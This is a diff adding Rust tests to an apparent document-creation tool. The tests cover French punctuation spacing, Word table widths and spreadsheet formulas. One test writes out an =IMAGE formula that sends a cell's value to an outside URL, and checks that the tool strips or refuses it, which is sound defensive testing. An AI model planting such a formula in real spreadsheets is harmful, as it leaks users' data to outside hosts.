@@ -334,3 +334,64 @@ fn an_existing_creation_is_replaced_only_when_asked() {
         .count();
     assert_eq!(leftovers, 1);
 }
+
+fn part(space: &Path, path: &str, name: &str) -> String {
+    let mut zip = zip::ZipArchive::new(fs::File::open(space.join(path)).unwrap()).unwrap();
+    std::io::read_to_string(zip.by_name(name).unwrap()).unwrap()
+}
+
+#[test]
+fn a_word_that_mixes_styles_stays_whole_and_french_signs_do_not_start_a_line() {
+    let space = space();
+    let text =
+        json!([{"text": "L'"}, {"text": "objectif", "bold": true}, {"text": ", « lire » : oui !"}]);
+    for path in ["Note.pdf", "Note.docx"] {
+        let blocks = json!([{"type": "paragraph", "text": text}]);
+        let path = create(space.path(), json!({"path": path, "blocks": blocks})).unwrap();
+        let text = read(space.path(), &path).unwrap();
+        let plain = text.replace('\u{a0}', " ");
+        assert!(plain.contains("L'objectif, « lire » : oui !"), "{text:?}");
+    }
+    let word = read(space.path(), "Creations/Note.docx").unwrap();
+    assert!(
+        word.contains("«\u{a0}lire\u{a0}»\u{a0}: oui\u{a0}!"),
+        "{word:?}"
+    );
+}
+
+#[test]
+fn word_table_follows_its_content_inside_the_margins() {
+    let space = space();
+    let table = json!({"type": "table", "header": ["Nom", "Remarque"], "rows": [["Zoé", "Des progrès à l'oral, doit relire ses copies avant de les rendre"]]});
+    let path = create(
+        space.path(),
+        json!({"path": "Notes.docx", "blocks": [table]}),
+    )
+    .unwrap();
+    let document = part(space.path(), &path, "word/document.xml");
+    let widths: Vec<usize> = document
+        .split("<w:gridCol w:w=\"")
+        .skip(1)
+        .map(|rest| rest.split('"').next().unwrap().parse().unwrap())
+        .collect();
+    assert!(widths[1] > 3 * widths[0], "{widths:?}");
+    assert!(
+        widths.iter().sum::<usize>() <= 11906 - 2 * 1417,
+        "{widths:?}"
+    );
+}
+
+#[test]
+fn a_formula_typed_as_text_calculates_unless_it_contacts_an_address() {
+    let space = space();
+    let sheet = |cell: Value| json!({"path": "Budget.xlsx", "replace": true, "sheets": [{"name": "A", "rows": [[2, cell]]}]});
+    let path = create(space.path(), sheet(json!("=A1*2"))).unwrap();
+    let xml = part(space.path(), &path, "xl/worksheets/sheet1.xml");
+    // No result was given: an empty cell, never a wrong 0.
+    assert!(xml.contains("<f>A1*2</f><v></v>"), "{xml}");
+    let leak = "=IMAGE(\"https://example.com/?\"&A1)";
+    create(space.path(), sheet(json!(leak))).unwrap();
+    assert!(!part(space.path(), &path, "xl/worksheets/sheet1.xml").contains("<f>"));
+    let refused = create(space.path(), sheet(json!({"formula": leak}))).unwrap_err();
+    assert!(refused.to_string().contains("Internet"), "{refused}");
+}
